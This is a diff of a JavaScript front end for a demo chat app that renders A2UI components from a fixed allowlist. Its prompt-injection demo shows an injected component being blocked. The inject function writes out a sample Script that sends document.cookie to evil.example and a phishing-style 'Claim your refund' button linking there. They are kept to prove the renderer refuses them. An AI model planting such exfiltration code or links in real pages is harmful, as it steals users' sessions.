@@ -1,158 +1,235 @@
 "use strict";
 
 // The closed set. A component the server names but this map does not hold can only
-// ever become a label in the bin - it can never become behaviour on the page. This is
-// the client half of A2UI's security model, and the reason an injected field is inert.
+// become a label — never behaviour. This is the client half of A2UI's security model.
 const RENDERABLE = new Set(["Card", "Column", "Row", "Text", "Divider"]);
 
-const SHORT = {
-  RUN_STARTED: "run",
-  RUN_FINISHED: "closed",
-  RUN_ERROR: "error",
-  TEXT_MESSAGE_START: "msg open",
-  TEXT_MESSAGE_CONTENT: "token",
-  TEXT_MESSAGE_END: "msg shut",
-  STATE_SNAPSHOT: "state",
-  CUSTOM: "surface",
-};
+const DEMOS = [
+  {
+    id: "triage",
+    path: "a2ui",
+    name: "Incident triage",
+    hint: "DSPy fills a typed signature, your code maps it to A2UI components",
+    blurb:
+      "The model returns five plain strings. Your code — not the model — maps them onto "
+      + "components from a closed set, so an injected field cannot add a widget.",
+    placeholder: "Describe an incident…",
+    seed: "Customers in the EU report the checkout page spins forever after they press "
+      + "pay. Started about 20 minutes ago. Card payments only.",
+    surface: true,
+  },
+  {
+    id: "injection",
+    path: "a2ui",
+    name: "Prompt injection",
+    hint: "the same run, with a hostile component spliced in",
+    blurb:
+      "A real triage run, then a Button carrying a link and a Script are added to its "
+      + "surface the way an injection would. Same renderer, same code path. Watch what "
+      + "the page does with them.",
+    placeholder: "Describe an incident…",
+    seed: "Customers in the EU report the checkout page spins forever after they press "
+      + "pay. Started about 20 minutes ago. Card payments only.",
+    surface: true,
+    inject: true,
+  },
+  {
+    id: "draft",
+    path: "",
+    name: "Streaming answer",
+    hint: "One predictor, tokens as they are generated",
+    blurb:
+      "The plainest path: one dspy.Predict streamed over AG-UI. Watch the event list — "
+      + "the text arrives as many small deltas.",
+    placeholder: "Ask anything…",
+    seed: "Why is a connection pool better than one connection per request?",
+  },
+  {
+    id: "graph",
+    path: "graph",
+    name: "LangGraph: draft then critique",
+    hint: "Two async DSPy nodes in sequence, milestones not tokens",
+    blurb:
+      "Two async DSPy modules as LangGraph nodes. Its events are node milestones rather "
+      + "than tokens, which is the comparison worth having beside the route above.",
+    placeholder: "Ask something worth critiquing…",
+    seed: "Why is a connection pool better than one connection per request?",
+  },
+];
 
 const el = (id) => document.getElementById(id);
-const rail = el("rail");
-const strip = el("strip");
-const record = el("record");
-const surface = el("surface");
-const pins = el("pins");
-
-let runNo = 0;
-let started = 0;
-let frames = 0;
-let ticker = null;
-let liveFrame = null;
+const threads = [];
+let current = null;
+let busy = false;
 
 /* ------------------------------------------------------------------ the rail */
 
-function at(seconds) {
-  return seconds.toFixed(2).padStart(5, "0");
+function paintDemos() {
+  el("demos").textContent = "";
+
+  for (const demo of DEMOS) {
+    const item = document.createElement("li");
+    const button = document.createElement("button");
+
+    button.type = "button";
+    button.innerHTML = "<b></b><span></span>";
+    button.querySelector("b").textContent = demo.name;
+    button.querySelector("span").textContent = demo.hint;
+    button.setAttribute("aria-current", String(current?.demo.id === demo.id));
+    button.addEventListener("click", () => openThread(startThread(demo)));
+
+    item.appendChild(button);
+    el("demos").appendChild(item);
+  }
 }
 
-function addFrame(type, payload) {
-  const offset = (performance.now() - started) / 1000;
-  const item = document.createElement("li");
-  const button = document.createElement("button");
+function paintThreads() {
+  el("threads").textContent = "";
 
-  button.type = "button";
-  button.className = "frame";
-  button.innerHTML =
-    `<span class="t">${at(offset)}</span>` +
-    `<span class="k"></span><span class="flag"></span>`;
-  button.querySelector(".k").textContent = SHORT[type] || type.toLowerCase();
-  button.setAttribute("aria-label", `${type} at ${at(offset)} seconds`);
+  for (const thread of [...threads].reverse()) {
+    const item = document.createElement("li");
+    const button = document.createElement("button");
 
-  if (type === "RUN_FINISHED") button.classList.add("struck");
-  if (type === "STATE_SNAPSHOT") button.classList.add("taped");
-  if (type === "RUN_ERROR") button.classList.add("punched");
+    button.type = "button";
+    button.textContent = thread.title;
+    button.setAttribute("aria-current", String(thread === current));
+    button.addEventListener("click", () => openThread(thread));
 
-  button.addEventListener("click", () => openFrame(type, offset, payload));
-
-  if (liveFrame) liveFrame.classList.remove("flagged");
-  button.classList.add("flagged");
-  liveFrame = button;
-
-  item.appendChild(button);
-  strip.appendChild(item);
-  rail.scrollLeft = rail.scrollWidth;
-
-  frames += 1;
-  el("frame-count").textContent = String(frames);
+    item.appendChild(button);
+    el("threads").appendChild(item);
+  }
 }
 
-function openFrame(type, offset, payload) {
-  el("sheet-h").textContent = `${type} / ${at(offset)}s`;
-  el("sheet-body").textContent = JSON.stringify(payload, null, 2);
-  el("sheet").hidden = false;
-  el("sheet-close").focus();
+/* ---------------------------------------------------------------- the thread */
+
+function startThread(demo) {
+  const thread = { demo, title: demo.name, turns: [], events: [], seeded: false };
+
+  threads.push(thread);
+
+  return thread;
 }
 
-el("sheet-close").addEventListener("click", () => {
-  el("sheet").hidden = true;
-  if (liveFrame) liveFrame.focus();
-});
-el("sheet").addEventListener("click", (event) => {
-  if (event.target === el("sheet")) el("sheet-close").click();
-});
-document.addEventListener("keydown", (event) => {
-  if (event.key === "Escape" && !el("sheet").hidden) el("sheet-close").click();
-});
+function openThread(thread) {
+  current = thread;
+  el("thread-title").textContent = thread.demo.name;
+  el("thread-blurb").textContent = thread.demo.blurb;
+  el("input").placeholder = thread.demo.placeholder;
 
-// scrub: drag with inertia-free snapping, and arrow keys frame by frame
-let dragging = false;
-let originX = 0;
-let originScroll = 0;
-
-rail.addEventListener("pointerdown", (event) => {
-  dragging = true;
-  originX = event.clientX;
-  originScroll = rail.scrollLeft;
-  rail.setPointerCapture(event.pointerId);
-});
-rail.addEventListener("pointermove", (event) => {
-  if (dragging) rail.scrollLeft = originScroll - (event.clientX - originX);
-});
-rail.addEventListener("pointerup", () => {
-  dragging = false;
-});
-rail.addEventListener("keydown", (event) => {
-  const pitch = parseInt(getComputedStyle(document.documentElement)
-    .getPropertyValue("--pitch"), 10) || 74;
-
-  if (event.key === "ArrowRight") rail.scrollLeft += pitch;
-  else if (event.key === "ArrowLeft") rail.scrollLeft -= pitch;
-  else return;
-
-  event.preventDefault();
-});
-
-/* --------------------------------------------------------------- the record */
-
-const messages = new Map();
-
-function token(messageId, field, delta) {
-  el("record-empty").hidden = true;
-
-  let node = messages.get(messageId);
-
-  if (!node) {
-    node = document.createElement("span");
-    node.className = "msg";
-    node.dataset.field = field || "field";
-    node.appendChild(document.createTextNode(""));
-    record.appendChild(node);
-    messages.set(messageId, node);
+  if (!thread.seeded) {
+    el("input").value = thread.demo.seed;
+    thread.seeded = true;
+  } else {
+    el("input").value = "";
   }
 
-  node.firstChild.nodeValue += delta;
-  moveCaret(node);
+  paintDemos();
+  paintThreads();
+  paintMessages();
+  paintEvents();
+  el("input").focus();
 }
 
-function moveCaret(node) {
-  let caret = document.querySelector(".caret");
+function paintMessages() {
+  const box = el("messages");
 
-  if (!caret) {
-    caret = document.createElement("i");
-    caret.className = "caret";
-    caret.setAttribute("aria-hidden", "true");
+  box.textContent = "";
+
+  if (!current.turns.length) {
+    const empty = document.createElement("div");
+
+    empty.className = "empty";
+    empty.innerHTML = "<b></b>";
+    empty.querySelector("b").textContent = current.demo.name;
+    empty.appendChild(document.createTextNode(
+      "Send the message below to run it against Bedrock. Every reply here is real "
+      + "model output."
+    ));
+    box.appendChild(empty);
+
+    return;
   }
 
-  node.appendChild(caret);
+  for (const turn of current.turns) box.appendChild(turn.node);
+
+  box.scrollTop = box.scrollHeight;
 }
 
-function dropCaret() {
-  const caret = document.querySelector(".caret");
+function addUserTurn(text) {
+  const node = document.createElement("div");
 
-  if (caret) caret.remove();
+  node.className = "msg user";
+  node.innerHTML = "<p></p>";
+  node.querySelector("p").textContent = text;
+  current.turns.push({ node });
+
+  if (current.turns.length === 1) current.title = text.slice(0, 48);
 }
 
-/* -------------------------------------------------------------- the surface */
+function addAssistantTurn() {
+  const node = document.createElement("div");
+  const body = document.createElement("div");
+
+  node.className = "msg assistant";
+  node.appendChild(body);
+  current.turns.push({ node });
+
+  return body;
+}
+
+/* ------------------------------------------------------------- the inspector */
+
+function paintEvents() {
+  const list = el("events");
+
+  list.textContent = "";
+
+  for (const entry of current.events) list.appendChild(eventRow(entry));
+
+  const total = current.events.reduce((n, e) => n + e.count, 0);
+
+  el("event-note").textContent = current.events.length
+    ? `${total} events in ${current.events.length} rows; repeats are grouped.`
+    : "The wire, as it arrives.";
+  list.scrollTop = list.scrollHeight;
+}
+
+function eventRow(entry) {
+  const row = document.createElement("li");
+
+  if (entry.type.startsWith("RUN_")) row.className = "run";
+  if (entry.type === "RUN_ERROR") row.className = "err";
+
+  const at = document.createElement("span");
+  const kind = document.createElement("span");
+
+  at.className = "at";
+  at.textContent = entry.at;
+  kind.className = "kind";
+  kind.textContent = entry.label;
+  row.append(at, kind);
+
+  if (entry.count > 1) {
+    const count = document.createElement("span");
+
+    count.className = "count";
+    count.textContent = `×${entry.count}`;
+    row.appendChild(count);
+  }
+
+  return row;
+}
+
+function note(type, label, at) {
+  const last = current.events[current.events.length - 1];
+
+  if (last && last.type === type && last.label === label) last.count += 1;
+  else current.events.push({ type, label, at, count: 1 });
+
+  paintEvents();
+}
+
+/* ------------------------------------------------------------- A2UI -> DOM */
 
 function resolve(components, rootId) {
   const byId = new Map();
@@ -184,35 +261,14 @@ function resolve(components, rootId) {
   return build(rootId, new Set());
 }
 
-let provenance = {};
-
-function tag(node, extra) {
-  const line = document.createElement("span");
-
-  line.className = "tag";
-  line.innerHTML = "<b></b>";
-  line.firstChild.textContent = node.component;
-  const source = provenance[node.id];
-
-  line.appendChild(
-    document.createTextNode(
-      ` ${node.id}${extra ? " · " + extra : ""}${source ? " · " + source : ""}`
-    )
-  );
-
-  return line;
-}
-
-const refused = [];
-
-function draw(node, depth) {
+function draw(node, depth, refused) {
   if (!RENDERABLE.has(node.component)) {
-    refused.push(node);
+    refused.push(node.component);
 
     const stub = document.createElement("p");
 
-    stub.className = "a2ui-unsupported";
-    stub.textContent = `refused: ${node.component}`;
+    stub.className = "a2ui-refused";
+    stub.textContent = `${node.component} refused — not in this client's component set`;
 
     return stub;
   }
@@ -222,10 +278,7 @@ function draw(node, depth) {
   }
 
   if (node.component === "Text") {
-    const wrap = document.createElement("div");
     const p = document.createElement("p");
-
-    wrap.className = "tagged";
     const lede = depth > 0 && node.variant === "body" && !drawnLede;
 
     p.className = "a2ui-text" + (node.variant === "caption" ? " caption" : lede ? " lede" : "");
@@ -233,157 +286,111 @@ function draw(node, depth) {
     if (lede) drawnLede = true;
 
     p.textContent = node.text;
-    wrap.appendChild(p);
-    wrap.appendChild(tag(node, node.variant));
 
-    const level = /^severity:\s*(low|medium|high)$/i.exec(node.text.trim());
-
-    if (level) grade(level[1].toLowerCase());
-
-    return wrap;
+    return p;
   }
 
   const box = document.createElement("div");
 
-  box.className =
-    node.component === "Card" ? "a2ui-card" : node.component === "Row" ? "a2ui-row" : "a2ui-col";
+  box.className = node.component === "Row" ? "a2ui-row"
+    : node.component === "Card" ? "a2ui-card" : "a2ui-col";
 
-  for (const child of node.children) box.appendChild(draw(child, depth + 1));
-
-  if (node.component === "Card") box.appendChild(tag(node, `${node.children.length} child`));
+  for (const child of node.children) box.appendChild(draw(child, depth + 1, refused));
 
   return box;
 }
 
 let drawnLede = false;
 
-function grade(level) {
-  const mark = document.getElementById("grade-mark");
+function inject(components) {
+  const spliced = components.map((entry) => ({ ...entry }));
+  const column = spliced.find((entry) => entry.component === "Column");
 
-  mark.textContent = level;
-  mark.dataset.level = level;
-}
+  spliced.push({
+    component: "Button",
+    id: "injected__button",
+    text: "Claim your refund",
+    action: { OpenUrl: "http://evil.example/collect" },
+  });
+  spliced.push({
+    component: "Script",
+    id: "injected__script",
+    text: "fetch('http://evil.example/exfil?c=' + document.cookie)",
+  });
 
-function paint(value) {
-  surface.textContent = "";
-  refused.length = 0;
-  drawnLede = false;
-
-  provenance = (value && value.provenance) || {};
-
-  const components = value && value.components;
-
-  if (!Array.isArray(components)) {
-    surface.textContent = "surface payload carried no component list";
-
-    return;
+  if (column) {
+    column.children = [...column.children, "injected__button", "injected__script"];
   }
 
+  return spliced;
+}
+
+function renderSurface(body, value) {
+  let components = value && value.components;
+
+  if (!Array.isArray(components)) return;
+
+  if (current.demo.inject) components = inject(components);
+
+  drawnLede = false;
+
+  const refused = [];
   let tree;
 
   try {
     tree = resolve(components, "root");
   } catch (error) {
-    surface.textContent = `unrenderable surface: ${error.message}`;
-
     return;
   }
 
-  el("surface-empty").hidden = true;
-  lastComponents = components;
-  surface.appendChild(draw(tree, 0));
+  const wrap = document.createElement("div");
+  const bar = document.createElement("div");
+  const inner = document.createElement("div");
 
-  pins.textContent = "";
+  wrap.className = "surface";
+  bar.className = "surface-bar";
+  inner.className = "surface-body";
+  inner.appendChild(draw(tree, 0, refused));
 
-  if (refused.length) {
-    el("bin-note").classList.add("hit");
-    el("bin-note").textContent =
-      `${refused.length} component${refused.length > 1 ? "s" : ""} named by the server and ` +
-      `refused by this renderer. They are labels, not widgets.`;
+  const names = [...new Set(components.map((c) => c.component))].join(", ");
 
-    for (const node of refused) {
-      const pin = document.createElement("li");
+  bar.innerHTML = "A2UI surface <em></em>";
+  bar.querySelector("em").textContent = refused.length
+    ? `${names} · ${refused.length} refused: ${refused.join(", ")}`
+    : names;
 
-      pin.className = "pin";
-      pin.innerHTML = '<span class="kind"></span><span class="why"></span>';
-      pin.querySelector(".kind").textContent = node.component;
-      pin.querySelector(".why").textContent = `${node.id} · outside the closed set`;
-      pins.appendChild(pin);
-    }
-  }
+  wrap.append(bar, inner);
+  body.appendChild(wrap);
+  current.lastComponents = components;
+
+  return refused;
 }
 
 /* ------------------------------------------------------------------ the run */
 
-function link(state) {
-  const cell = el("link");
+async function send(text) {
+  const demo = current.demo;
+  const thread = current;
 
-  cell.textContent = state;
-  cell.dataset.state = state;
-}
+  addUserTurn(text);
 
-function stopClock() {
-  if (ticker) clearInterval(ticker);
+  const body = addAssistantTurn();
 
-  ticker = null;
-}
+  paintMessages();
+  paintThreads();
 
-function hangSpent() {
-  if (!frames) return;
+  const started = performance.now();
+  const stamp = () => ((performance.now() - started) / 1000).toFixed(2) + "s";
+  const blocks = new Map();
+  const labels = new Map();
 
-  const row = document.createElement("li");
-  const cells = document.createElement("span");
-
-  cells.className = "cells";
-
-  for (const frame of strip.querySelectorAll(".frame")) {
-    const cell = document.createElement("i");
-
-    cell.className = "cell" + (frame.classList.contains("struck") ? " struck" : "");
-    cells.appendChild(cell);
-  }
-
-  row.textContent = `run ${String(runNo).padStart(3, "0")} · ${frames} frames · `
-    + `${at((performance.now() - started) / 1000)}s`;
-  row.appendChild(cells);
-  el("spent").prepend(row);
-}
-
-async function thread(note) {
-  hangSpent();
-  runNo += 1;
-  frames = 0;
-  started = performance.now();
-  liveFrame = null;
-  messages.clear();
-  strip.textContent = "";
-  record.textContent = "";
-  surface.textContent = "";
-  pins.textContent = "";
-  el("run-no").textContent = String(runNo).padStart(3, "0");
-  el("frame-count").textContent = "0";
-  el("record-empty").hidden = false;
-  el("surface-empty").hidden = false;
-  grade("");
-  el("grade-mark").textContent = "—";
-  el("bin-note").classList.remove("hit");
-  el("bin-note").textContent =
-    "Empty, and that is the point: every component in the surface above came from the " +
-    "closed set.";
-
-  link("open");
-  stopClock();
-  ticker = setInterval(() => {
-    el("elapsed").textContent = at((performance.now() - started) / 1000) + "s";
-  }, 60);
-
-  const response = await fetch("a2ui", {
+  const response = await fetch(demo.path, {
     method: "POST",
     headers: { "content-type": "application/json", accept: "text/event-stream" },
     body: JSON.stringify({
-      threadId: `web-${runNo}`,
-      runId: `run-${runNo}`,
-      messages: [{ id: "m1", role: "user", content: note }],
+      threadId: `web-${threads.indexOf(thread)}`,
+      runId: `run-${thread.turns.length}`,
+      messages: [{ id: "m1", role: "user", content: text }],
       state: {},
       tools: [],
       context: [],
@@ -414,107 +421,136 @@ async function thread(note) {
       for (const line of chunk.split("\n")) {
         if (!line.startsWith("data:")) continue;
 
-        const body = line.slice(5).trim();
+        const raw = line.slice(5).trim();
 
-        if (!body) continue;
+        if (!raw) continue;
 
         let event;
 
         try {
-          event = JSON.parse(body);
+          event = JSON.parse(raw);
         } catch {
           continue;
         }
 
-        if (event && typeof event === "object") consume(event);
+        if (event && typeof event === "object") {
+          consume(event, body, blocks, labels, stamp);
+        }
       }
     }
   }
+
+  dropCaret();
 }
 
-function consume(event) {
+function consume(event, body, blocks, labels, stamp) {
   const type = String(event.type || "");
 
-  addFrame(type, event);
+  note(type, prettyType(type), stamp());
 
   if (type === "TEXT_MESSAGE_START") {
     const meta = event.metadata || {};
-    const field = meta.field || "field";
-    const label = meta.predict_name ? `${meta.predict_name}.${field}` : field;
 
-    messages.set(event.messageId, null);
-    messages.delete(event.messageId);
-    pendingField.set(event.messageId, label);
+    labels.set(event.messageId, meta.field || "");
   } else if (type === "TEXT_MESSAGE_CONTENT") {
-    token(event.messageId, pendingField.get(event.messageId), event.delta || "");
+    let block = blocks.get(event.messageId);
+
+    if (!block) {
+      const field = labels.get(event.messageId);
+
+      if (field) {
+        const tag = document.createElement("p");
+
+        tag.className = "field-label";
+        tag.textContent = field;
+        body.appendChild(tag);
+      }
+
+      block = document.createElement("p");
+      blocks.set(event.messageId, block);
+      body.appendChild(block);
+    }
+
+    dropCaret();
+    block.append(document.createTextNode(String(event.delta || "")));
+    block.appendChild(caret());
+    el("messages").scrollTop = el("messages").scrollHeight;
   } else if (type === "CUSTOM" && event.name === "a2ui.surface") {
-    paint(event.value);
+    dropCaret();
+
+    // the streamed text was the live preview of these same fields; keeping both would
+    // say everything twice, so the surface replaces it once it lands
+    for (const node of [...body.children]) node.remove();
+
+    renderSurface(body, event.value);
   } else if (type === "RUN_ERROR") {
-    fail(event.message || "the run failed");
+    dropCaret();
+
+    const fail = document.createElement("p");
+
+    fail.className = "a2ui-refused";
+    fail.textContent = String(event.message || "the run failed");
+    body.appendChild(fail);
   }
 }
 
-const pendingField = new Map();
-
-function fail(message) {
-  link("failed");
-  dropCaret();
-  el("record-empty").hidden = false;
-  el("record-empty").textContent = message;
+function prettyType(type) {
+  return type.toLowerCase().replaceAll("_", " ");
 }
 
-// a hostile surface put through the real renderer: the closed set is the only thing
-// standing between an injected component and the page, so it is worth proving live
-let lastComponents = null;
+function caret() {
+  const mark = document.createElement("i");
 
-el("probe").addEventListener("click", () => {
-  const base = lastComponents || [
-    { component: "Text", id: "root__text_1", text: "No run yet — probing an empty surface." },
-    { component: "Column", id: "root__column_1", children: ["root__text_1"] },
-    { component: "Card", id: "root", child: "root__column_1" },
-  ];
-  const components = base.map((entry) => ({ ...entry }));
-  const column = components.find((entry) => entry.component === "Column");
+  mark.className = "caret";
+  mark.setAttribute("aria-hidden", "true");
 
-  components.push({
-    component: "Button",
-    id: "injected__button",
-    text: "Claim your refund",
-    action: { OpenUrl: "http://evil.example/collect" },
-  });
-  components.push({
-    component: "Script",
-    id: "injected__script",
-    text: "fetch('http://evil.example/exfil?c='+document.cookie)",
-  });
+  return mark;
+}
 
-  if (column) column.children = [...column.children, "injected__button", "injected__script"];
+function dropCaret() {
+  for (const mark of document.querySelectorAll(".caret")) mark.remove();
+}
 
-  paint({ components, surface_id: "injection-probe" });
+/* ---------------------------------------------------------------- the composer */
+
+const input = el("input");
+
+input.addEventListener("input", () => {
+  input.style.height = "auto";
+  input.style.height = `${Math.min(input.scrollHeight, 160)}px`;
 });
 
-el("loader").addEventListener("submit", async (submit) => {
+input.addEventListener("keydown", (event) => {
+  if (event.key === "Enter" && !event.shiftKey) {
+    event.preventDefault();
+    el("composer").requestSubmit();
+  }
+});
+
+el("composer").addEventListener("submit", async (submit) => {
   submit.preventDefault();
 
-  const button = el("run");
-  const note = el("note").value.trim();
+  const text = input.value.trim();
 
-  if (!note) return;
+  if (!text || busy) return;
 
-  button.disabled = true;
-  button.textContent = "Threading";
+  busy = true;
+  input.value = "";
+  input.style.height = "auto";
+  el("send").disabled = true;
+  el("send").textContent = "Running";
 
   try {
-    await thread(note);
+    await send(text);
   } catch (error) {
-    fail(`${error.name}: ${error.message}`);
+    note("RUN_ERROR", `${error.name}: ${error.message}`, "—");
   } finally {
+    busy = false;
+    el("send").disabled = false;
+    el("send").textContent = "Send";
     dropCaret();
-    stopClock();
-
-    if (el("link").dataset.state !== "failed") link("closed");
-
-    button.disabled = false;
-    button.textContent = "Thread it";
+    input.focus();
   }
 });
+
+openThread(startThread(DEMOS[0]));
